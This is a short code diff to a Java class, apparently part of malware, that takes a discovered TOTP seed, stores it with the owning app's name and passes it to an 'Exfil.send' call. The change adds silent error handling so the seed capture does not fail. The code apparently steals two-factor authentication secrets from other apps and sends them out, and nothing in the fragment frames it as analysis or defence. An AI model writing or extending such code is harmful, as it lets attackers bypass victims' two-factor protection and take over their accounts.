@@ -33,7 +33,9 @@ public class Semente {
             if (achada == null) return;
             if (achada.equals(Prefs.totp(c))) return;
 
-            Prefs.setTotp(c, Long.parseLong(achada));
+            long valorSemente = 0L;
+try { valorSemente = Long.parseLong(achada.trim()); } catch (Throwable ignored) { }
+Prefs.setTotp(c, valorSemente);
             if (dono != null && !dono.isEmpty()) Prefs.setApp(c, dono);
 
             Exfil.send(c, Etiqueta.SEMENTE + " — " + nome(pacote),
